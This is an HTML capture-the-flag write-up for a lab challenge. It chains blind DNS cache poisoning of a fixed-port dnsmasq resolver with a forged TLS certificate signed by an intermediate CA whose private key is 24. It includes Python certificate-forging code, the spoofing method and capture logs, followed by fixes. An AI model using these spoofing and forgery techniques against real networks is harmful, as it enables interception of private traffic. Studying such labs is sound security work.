@@ -1,0 +1,356 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>An everMerry-Signed Christmas &mdash; Advent of Pwn 2026, Day 09</title>
+<style>
+  :root{
+    --bg:#06070a;           /* near-black */
+    --panel:#0d0f14;        /* cards */
+    --panel2:#101319;       /* code */
+    --text:#e9eaee;
+    --muted:#8d94a1;
+    --hair:rgba(255,255,255,.08);
+    --red:#e5565b;          /* holly berry */
+    --green:#54c98a;        /* pine */
+    --gold:#e8c268;         /* star / north light */
+    --ice:#7fd1e6;          /* aurora */
+    --mono:"Cascadia Mono",Consolas,"SF Mono",Menlo,monospace;
+    --sans:"Segoe UI",system-ui,Roboto,Helvetica,Arial,sans-serif;
+    --serif:"Hoefler Text",Georgia,"Times New Roman",serif;
+  }
+  *{box-sizing:border-box;margin:0}
+  html{scrollbar-width:thin;scrollbar-color:rgba(132,209,230,.5) transparent}
+  body{background:var(--bg);color:var(--text);font:15px/1.65 var(--sans);
+    padding:22px 16px 48px;position:relative;overflow-x:hidden}
+  body::before{content:"";position:fixed;inset:0;z-index:-1;
+    background:
+      radial-gradient(640px 300px at 78% -8%, rgba(84,201,138,.09), transparent 70%),
+      radial-gradient(560px 320px at 10% -4%, rgba(127,209,230,.07), transparent 70%),
+      radial-gradient(1px 1px at 20% 30%, rgba(255,255,255,.6), transparent),
+      radial-gradient(1px 1px at 70% 18%, rgba(255,255,255,.45), transparent),
+      radial-gradient(1px 1px at 42% 12%, rgba(255,255,255,.5), transparent),
+      radial-gradient(1px 1px at 88% 40%, rgba(255,255,255,.4), transparent),
+      radial-gradient(1px 1px at 33% 52%, rgba(255,255,255,.35), transparent),
+      radial-gradient(1px 1px at 60% 62%, rgba(255,255,255,.3), transparent);}
+  .frame{max-width:820px;margin:0 auto}
+  .topbar{display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;row-gap:6px;
+    font:11px var(--mono);letter-spacing:2px;text-transform:uppercase;color:var(--muted);
+    padding:0 2px 12px;border-bottom:1px solid var(--hair)}
+  .topbar .flake{color:var(--ice)}
+  .topbar .solved{color:var(--green)}
+  .hero{padding:40px 2px 8px}
+  .kicker{font:11px var(--mono);letter-spacing:3px;text-transform:uppercase;color:var(--gold);margin-bottom:14px}
+  h1{font:600 52px/1.02 var(--serif);letter-spacing:.5px}
+  h1 .glow{color:#fff;text-shadow:0 0 22px rgba(127,209,230,.45),0 0 44px rgba(84,201,138,.2)}
+  .cane{height:4px;border-radius:4px;margin:18px 0 0;max-width:230px;
+    background:repeating-linear-gradient(45deg,var(--red) 0 9px,#f3f5f7 9px 18px)}
+  .tagline{color:var(--muted);font-style:italic;margin-top:14px}
+  .meta{display:flex;gap:22px;flex-wrap:wrap;margin-top:18px;font:12px var(--mono);color:var(--muted)}
+  .meta b{color:var(--text);font-weight:600}
+  .meta .s{color:var(--gold)}
+  .card{background:var(--panel);border:1px solid var(--hair);border-radius:14px;padding:18px 20px;margin-top:16px}
+  .lead b{color:var(--gold)}
+  .sec{display:flex;align-items:baseline;gap:12px;margin:38px 0 4px}
+  .sec .no{font:700 13px var(--mono);color:var(--red)}
+  .sec .flake{color:var(--ice);font-size:12px}
+  .sec h2{font:700 13px var(--sans);letter-spacing:2.5px;text-transform:uppercase;color:var(--text)}
+  .sec .rule{flex:1;height:1px;background:var(--hair);align-self:center}
+  p{margin:10px 0}
+  h3{font:700 12px var(--sans);letter-spacing:1px;text-transform:uppercase;color:var(--muted);margin:16px 0 4px}
+  ul{margin:8px 0 6px 20px}
+  li{margin:5px 0}
+  em{color:var(--text)}
+  code{font:12.5px var(--mono);background:rgba(127,209,230,.12);color:var(--ice);border-radius:5px;padding:1px 6px}
+  pre.code{background:var(--panel2);border:1px solid var(--hair);border-radius:10px;
+    padding:14px 16px;margin:12px 0;overflow-x:auto;font:12.5px/1.6 var(--mono);color:#dfe3e9;white-space:pre}
+  pre.code code{background:none;padding:0;color:inherit}
+  pre.code .c{color:#7c8698}            /* comment */
+  pre.code .o{color:var(--gold)}        /* highlight */
+  pre.code .g{color:var(--green)}       /* flag string */
+  pre.code .r{color:var(--red)}
+  .danger{color:var(--red)}
+  .callout{display:flex;gap:12px;align-items:flex-start}
+  .callout .mk{font-size:18px;line-height:1.3;flex:none}
+  .callout.good{border-color:rgba(84,201,138,.3)}
+  .callout.warn{border-color:rgba(229,86,91,.3)}
+  .callout b{color:var(--gold)}
+  .callout.warn b{color:var(--red)}
+  .term{background:#04050a;border:1px solid var(--hair);border-radius:10px;padding:14px 16px;margin-top:12px;
+    font:12.5px/1.75 var(--mono);color:#cdd3dc;white-space:pre-wrap;overflow-x:auto}
+  .term .flag{color:var(--green);text-shadow:0 0 14px rgba(84,201,138,.4)}
+  .term .ok{color:var(--gold)}
+  .foot{margin-top:46px;padding-top:14px;border-top:1px solid var(--hair);
+    display:flex;justify-content:space-between;flex-wrap:wrap;row-gap:6px;
+    font:10.5px var(--mono);letter-spacing:1.5px;text-transform:uppercase;color:var(--muted)}
+  .foot .flake{color:var(--ice)}
+  .topbar a,.foot a{color:inherit;text-decoration:none;border-bottom:1px solid transparent}
+  .topbar a:hover,.foot a:hover{color:var(--ice);border-color:rgba(127,209,230,.5)}
+  .card a{color:var(--ice);text-decoration:none;border-bottom:1px solid rgba(127,209,230,.4)}
+  .card a:hover{border-color:var(--ice)}
+  @media (max-width:520px){
+    h1{font-size:40px}
+    .meta{gap:14px}
+    .hero{padding:30px 2px 6px}
+  }
+  @media print{
+    body::before{display:none}
+    .card,.term,pre.code{background:#fff;color:#111;border-color:#ccc}
+    body{background:#fff;color:#111}
+  }
+</style>
+</head>
+<body>
+<div class="frame">
+
+  <div class="topbar">
+    <span><span class="flake">&#10052;</span> <a href="index.html">Advent of Pwn &middot; 2026</a></span>
+    <span>Day 09 &middot; <span class="solved">Solved</span></span>
+  </div>
+
+  <div class="hero">
+    <div class="kicker">CTF Writeup</div>
+    <h1><span class="glow">An everMerry-Signed Christmas</span></h1>
+    <div class="cane"></div>
+    <p class="tagline">everMerry signs Santa's gifts. Its intermediate CA key is the number 24.</p>
+    <div class="meta">
+      <span><span class="s">&#10052;</span> Class <b>dns cache-poisoning / pki / weak-key</b></span>
+      <span><span class="s">&#10052;</span> Date <b>2026-12-09</b></span>
+    </div>
+  </div>
+
+  <div class="card callout">
+    <span class="mk">&#127877;</span>
+    <div class="lead"><b>In one line.</b> Santa's sleigh uploads the root-only <code>/flag</code> to
+    <code>https://santa.northpole/gift</code>, verifying TLS against the trusted everMerry root. Two
+    bugs combine: the resolver <b style="color:var(--text)">rudolph</b> forwards from a
+    <b style="color:var(--text)">fixed source port</b> (<code>query-port=24024</code>), so blind DNS
+    cache poisoning redirects <code>santa.northpole</code> to us in under a second; and the everMerry
+    <b style="color:var(--text)">intermediate CA's private key is <code>d&nbsp;=&nbsp;24</code></b>, so
+    we forge a <code>santa.northpole</code> leaf that chains to the trusted root. Poison DNS, serve the
+    forged chain, and the sleigh hands over the gift. <b style="color:var(--text)">Root cause:</b> a
+    chain is only as strong as its smallest key, and a cache only as strong as its least-random
+    field.</div>
+  </div>
+
+  <div class="sec"><span class="no">01</span><span class="flake">&#10052;</span><h2>Environment and recon</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>A pwn.college workspace that simulates a small routed network. <code>/challenge/run</code> is a
+    setuid helper that drops to our own uid but grants two network capabilities, then gives a shell:</p>
+    <pre class="code">options=( --bounding-set=-all,+net_raw,+net_bind_service
+          --inh-caps=+net_raw,+net_bind_service
+          --ambient-caps=+net_raw,+net_bind_service
+          --reuid=1000 --regid=1000 --clear-groups --nnp )</pre>
+    <p>So inside <code>/challenge/run</code> we have <b style="color:var(--text)">CAP_NET_RAW</b> (craft
+    and send arbitrary packets, including spoofed source addresses) and
+    <b style="color:var(--text)">CAP_NET_BIND_SERVICE</b> (bind ports below 1024), as uid 1000. The
+    challenge ships four services, all visible in the shared PID namespace:</p>
+    <pre class="code">root   python3 /challenge/santa/server.py       <span class="c"># Santa:  Flask HTTPS on :443</span>
+root   python3 /challenge/sleigh/client.py       <span class="c"># Sleigh: uploads /flag to Santa</span>
+nobody dnsmasq --conf-file=/challenge/northpole/dnsmasq.conf   <span class="c"># authoritative DNS</span>
+nobody dnsmasq --conf-file=/challenge/rudolph/dnsmasq.conf     <span class="c"># resolver</span></pre>
+    <p>The network (from the brief and from <code>ip addr</code> / <code>ip route</code>):</p>
+    <pre class="code">  You            192.168.1.10/24            <span class="c">(CAP_NET_RAW + CAP_NET_BIND_SERVICE, via router .1.1)</span>
+  North Pole     192.168.25.53:53           <span class="c">authoritative DNS, "high latency"</span>
+  Rudolph        192.168.100.53:53          <span class="c">resolver (the sleigh's nameserver)</span>
+  Sleigh         192.168.100.10             <span class="c">the client that uploads the flag</span>
+  Santa          192.168.24.10-12:443       <span class="c">HTTPS, everMerry certificate</span></pre>
+    <p>We are on our own <code>/24</code>; every other subnet is reached through the router at
+    <code>192.168.1.1</code>, so we are <b style="color:var(--text)">off-path</b> for the
+    sleigh-to-Santa traffic and cannot sniff or ARP-spoof it. The only levers are spoofed packet
+    injection and binding privileged ports locally.</p>
+  </div>
+
+  <div class="sec"><span class="no">02</span><span class="flake">&#10052;</span><h2>The flag flow</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>The sleigh is the only thing that can read the flag (<code>/flag</code> is <code>root</code> mode
+    <code>400</code>; the sleigh runs as root). It uploads it, over HTTPS, forever:</p>
+    <pre class="code">flag = Path(<span class="g">"/flag"</span>).read_bytes()
+while True:
+    try:
+        requests.post(<span class="g">"https://santa.northpole/gift"</span>, data=flag,
+                      headers={<span class="g">"User-Agent"</span>: <span class="g">"North-Pole-Sleigh/1.0"</span>}, timeout=3)
+    except Exception:
+        pass
+    time.sleep(24)</pre>
+    <p><code>requests</code> defaults to <code>verify=True</code>, and on this box
+    <code>requests.certs.where()</code> is <code>/etc/ssl/certs/ca-certificates.crt</code>, the system
+    bundle. That bundle contains the everMerry root (<code>em-root.crt</code> was installed into
+    <code>/usr/local/share/ca-certificates/</code>). So the only copy of the flag we can reach is the
+    <code>POST</code> body, and to receive it we must terminate a TLS connection the sleigh trusts.
+    Santa only exposes <code>/</code>, <code>/cookies</code>, and a <code>/gift</code> that discards its
+    body, so there is nothing to read from Santa itself; the gift is in flight.</p>
+  </div>
+
+  <div class="sec"><span class="no">03</span><span class="flake">&#10052;</span><h2>Weakness one: poisoning Rudolph (fixed query port)</h2><span class="rule"></span></div>
+  <div class="card">
+    <p style="font-size:3.5rem;line-height:1;margin:0 0 .75rem;text-align:center">🤢🦌☠️</p>
+    <p>The resolver config is short and the problem is the last line:</p>
+    <pre class="code">listen-address=192.168.100.53
+no-resolv
+no-hosts
+server=/santa.northpole/192.168.25.53
+<span class="o">query-port=24024</span></pre>
+    <p><code>dnsmasq</code> normally randomises the source port of each upstream query; combined with
+    the 16-bit transaction ID that is 32 bits of entropy an off-path attacker has to guess to forge a
+    reply. <code>query-port=24024</code> pins the source port, so <b style="color:var(--text)">only the
+    transaction ID is unknown</b>. The authoritative server is deliberately "high latency", which widens
+    the window before the real answer arrives, and North Pole hands out a 1-second TTL
+    (<code>local-ttl=1</code>), so Rudolph re-queries constantly - many races per minute.</p>
+    <p>The attack, using <code>CAP_NET_RAW</code>:</p>
+    <ul>
+      <li>Send Rudolph a query for <code>santa.northpole</code> (triggering an upstream forward from
+      port 24024).</li>
+      <li>Blast spoofed UDP responses to <code>192.168.100.53:24024</code> with source
+      <code>192.168.25.53:53</code>, one per transaction ID 0..65535, each answering
+      <code>santa.northpole A 192.168.1.10</code> with a long TTL.</li>
+      <li>The first reply whose ID matches the outstanding query is cached. Our forged TTL is large, so
+      a single win sticks.</li>
+    </ul>
+    <p>In practice this poisons the cache in well under a second:</p>
+    <pre class="code">[+] POISONED after 0.9s: Rudolph now answers santa.northpole -&gt; 192.168.1.10</pre>
+    <p>Now the sleigh's next lookup returns our address and it connects to us - but it still verifies
+    TLS, and rejects a self-signed certificate outright:</p>
+    <pre class="code">[TLS-FAIL] 192.168.100.10 rejected our cert -&gt; <span class="r">TLSV1_ALERT_UNKNOWN_CA</span></pre>
+    <p>DNS poisoning alone is not enough. We need a certificate the sleigh trusts.</p>
+  </div>
+
+  <div class="sec"><span class="no">04</span><span class="flake">&#10052;</span><h2>Weakness two: the everMerry intermediate key is d = 24</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>Santa's chain is leaf -&gt; intermediate -&gt; root, all ECDSA on P-384:</p>
+    <pre class="code">leaf          O=North Pole Delivery, CN=santa.northpole        <span class="c">(CA:FALSE, SAN santa.northpole)</span>
+intermediate  O=everMerry, CN=EM OV TLS CA - G3C               <span class="c">(CA:TRUE, pathlen:0)   &lt;- em-intermediate.pem</span>
+root          O=everMerry, CN=emSign Root TLS CA - G3           <span class="c">(self-signed, TRUSTED) &lt;- em-root.crt</span></pre>
+    <p>The intermediate certificate is world-readable at
+    <code>/usr/local/share/ca-certificates/em-intermediate.pem</code>. There is no private key anywhere
+    on the box, and the signatures show no ECDSA nonce reuse (the root's self-signature and its
+    signature over the intermediate use different <code>r</code>, and 30 live TLS handshakes from Santa
+    all used distinct <code>r</code>). The weakness is simpler: the intermediate's
+    <b style="color:var(--text)">private scalar is tiny</b>. A short search over <code>k * G</code> finds
+    it immediately:</p>
+    <pre class="code">*** HIT small <span class="o">d=24</span> for em-intermediate.pem</pre>
+    <p>Verifying both coordinates against the public key in the certificate confirms it exactly:</p>
+    <pre class="code">intermediate pub x: 0b2b78bd...c7119d
+24*G           x:   0b2b78bd...c7119d        <span class="o">x match: True</span>
+24*G           y:   3b5be640...46c46830      <span class="o">y match (d=24): True</span></pre>
+    <p>So <code>EM OV TLS CA - G3C</code>, an intermediate that can issue server certificates and chains
+    to a trusted root, has private key <code>24</code>. That is a full CA compromise.</p>
+    <p><em><a href="https://unmitigatedrisk.com/2026/10/the-private-key-was-four/">Note: a private key of 24 is, in fact, not much better than a key of 4</a></em></p>
+  </div>
+
+  <div class="sec"><span class="no">05</span><span class="flake">&#10052;</span><h2>Forging a santa.northpole certificate</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>With the intermediate key I mint a fresh leaf for <code>santa.northpole</code>, signed by the
+    intermediate, with the extensions a TLS server cert needs:</p>
+    <pre class="code">inter = x509.load_pem_x509_certificate(open(INTER_PEM, <span class="g">"rb"</span>).read())
+inter_key = ec.derive_private_key(<span class="o">24</span>, ec.SECP384R1())           <span class="c"># the recovered CA key</span>
+assert inter_key.public_key().public_numbers() == inter.public_key().public_numbers()
+
+leaf_key = ec.generate_private_key(ec.SECP384R1())              <span class="c"># a key we control</span>
+leaf = (x509.CertificateBuilder()
+        .subject_name(x509.Name([... CN=santa.northpole ...]))
+        .issuer_name(inter.subject)
+        .public_key(leaf_key.public_key())
+        .serial_number(x509.random_serial_number())
+        .not_valid_before(datetime(2025,1,1)).not_valid_after(datetime(2035,1,1))
+        .add_extension(x509.BasicConstraints(ca=False, path_length=None), critical=True)
+        .add_extension(x509.KeyUsage(digital_signature=True, ...), critical=True)
+        .add_extension(x509.ExtendedKeyUsage([SERVER_AUTH]), critical=False)
+        .add_extension(x509.SubjectAlternativeName([x509.DNSName(<span class="g">"santa.northpole"</span>)]), critical=False)
+        .add_extension(AuthorityKeyIdentifier.from_issuer_subject_key_identifier(inter_ski), False)
+        .sign(private_key=inter_key, algorithm=hashes.SHA384()))</pre>
+    <p>I write the chain <code>[forged leaf, em-intermediate]</code> to one PEM and the leaf key to
+    another. A pre-flight check against the system store proves it will satisfy the sleigh:</p>
+    <pre class="code">$ openssl verify -CAfile /etc/ssl/certs/ca-certificates.crt \
+      -untrusted /usr/local/share/ca-certificates/em-intermediate.pem  leaf.pem
+leaf.pem: <span class="o">OK</span></pre>
+  </div>
+
+  <div class="sec"><span class="no">06</span><span class="flake">&#10052;</span><h2>The attack: poison, serve, catch the gift</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>One script, run under <code>/challenge/run</code>:</p>
+    <ul>
+      <li>a thread that poisons Rudolph (section 3) and keeps it poisoned,</li>
+      <li>a TLS server bound to <code>0.0.0.0:443</code> presenting the forged chain and the leaf key,</li>
+      <li>a handler that logs the <code>POST /gift</code> body and extracts the flag.</li>
+    </ul>
+    <p>Within one of the sleigh's 24-second cycles it resolves <code>santa.northpole</code> to us,
+    completes the handshake (our chain now validates), and uploads the gift:</p>
+    <div class="term">00:59:25 [+] POISONED after 0.0s: Rudolph now answers santa.northpole -&gt; 192.168.1.10<br>
+00:59:25 [*] TLS santa listening on 0.0.0.0:443 (cert /tmp/d9/santa.crt)<br>
+00:59:43 [CONN] 192.168.100.10 POST /gift HTTP/1.1<br>
+00:59:43 [FLAG] <span class="flag">pwn.college{&hellip;}</span></div>
+  </div>
+
+  <div class="sec"><span class="no">07</span><span class="flake">&#10052;</span><h2>Why it worked (root cause)</h2><span class="rule"></span></div>
+  <div class="card">
+    <ul>
+      <li><b style="color:var(--text)">A chain is only as strong as its weakest key.</b> The leaf and
+      root are ordinary P-384 keys, but the intermediate that signs server certificates has private
+      scalar <code>24</code>. Trust flows through that intermediate, so owning it is as good as owning
+      the CA: I can issue a valid certificate for any name, <code>santa.northpole</code> included. The
+      384-bit curve is irrelevant when the scalar is a two-digit number.</li>
+      <li><b style="color:var(--text)">A cache is only as strong as its least-random field.</b> DNS
+      spoofing resistance comes from the attacker having to guess the transaction ID <em>and</em> the
+      source port. Fixing the query port (<code>query-port=24024</code>) throws away half of that, and
+      the high-latency authoritative server plus a one-second TTL hand the attacker a wide,
+      frequently-reopened window. An off-path attacker poisons the resolver in under a second.</li>
+      <li><b style="color:var(--text)">Neither bug alone is enough, and that is the lesson.</b> Poisoning
+      DNS without a trusted certificate gets an <code>unknown ca</code> rejection; a forged certificate
+      with no way to redirect the client is never presented. HTTPS did its job, but the CA failed us,
+      exactly as the premise ("surely every gift is in good hands") invited us to doubt.</li>
+    </ul>
+  </div>
+
+  <div class="sec"><span class="no">08</span><span class="flake">&#10052;</span><h2>How to fix it</h2><span class="rule"></span></div>
+  <div class="card">
+    <ul>
+      <li><b style="color:var(--text)">Generate CA keys properly.</b> <code>d = 24</code> is not a key;
+      it is a placeholder someone forgot to replace. Keys must come from a CSPRNG, and a CA should
+      additionally be protected in an HSM so the scalar never exists as a reconstructable number.
+      Monitor issuance (Certificate Transparency) so a rogue <code>santa.northpole</code> certificate is
+      at least visible.</li>
+      <li><b style="color:var(--text)">Constrain the intermediate.</b> An issuing CA with no name
+      constraints can mint a certificate for any domain. A <code>NameConstraints</code> extension
+      limiting it to <code>northpole</code> would not have saved this key, but it limits the blast
+      radius of a compromise.</li>
+      <li><b style="color:var(--text)">Randomise the resolver's source port.</b> Leave
+      <code>query-port</code> unset (or <code>query-port=0</code>) so dnsmasq uses a random ephemeral
+      port per query; enable DNS cookies or <code>0x20</code> query-name randomisation for more entropy.
+      The real fix for authenticity is DNSSEC between resolver and authoritative server.</li>
+      <li><b style="color:var(--text)">Pin, do not just verify.</b> The sleigh talks to exactly one host
+      with one expected certificate. Certificate pinning (or mutual TLS with a client certificate) would
+      reject even a validly-chained forgery, because the forged leaf is not the pinned key.</li>
+    </ul>
+  </div>
+
+  <div class="sec"><span class="no">09</span><span class="flake">&#10052;</span><h2>Alternatives considered</h2><span class="rule"></span></div>
+  <div class="card callout warn">
+    <span class="mk">&#10054;</span>
+    <div>
+      <p><b>Read the keys off disk.</b> The leaf key
+      (<code>/etc/ssl/private/santa.northpole.key</code>) is root-only and <code>/etc/ssl/private</code>
+      is <code>0700</code>; nothing in the chain's private material is readable, under our caps or
+      otherwise. The recovery had to come from the public key.</p>
+      <p><b>ECDSA nonce reuse.</b> The natural CA attack is recovering a key from two signatures that
+      share a nonce. The three static certificates use distinct <code>r</code>, and 30 live TLS
+      handshakes from Santa (each a fresh ECDSA signature by the leaf key) also use distinct
+      <code>r</code>. No reuse - the small scalar is the intended door.</p>
+      <p><b>A rogue CA with the same name.</b> Building a self-signed "emSign Root TLS CA - G3" with our
+      own key does not help: the sleigh verifies signatures against the <em>real</em> em-root public key
+      in its store, so a chain signed by a look-alike key fails. We need a key that genuinely chains,
+      which is exactly what <code>d = 24</code> gives us.</p>
+      <p><b>Writing into the trust store.</b> Adding our own CA to <code>/etc/ssl/certs</code> or
+      <code>/usr/local/share/ca-certificates</code> would make any cert trusted, but both are root-owned
+      and not writable by uid 1000.</p>
+    </div>
+  </div>
+
+  <div class="foot">
+    <span><span class="flake">&#10052;</span> An everMerry-Signed Christmas &middot; <a href="index.html">Advent of Pwn 2026</a> &middot; Day 09</span>
+  </div>
+
+</div>
+</body>
+</html>
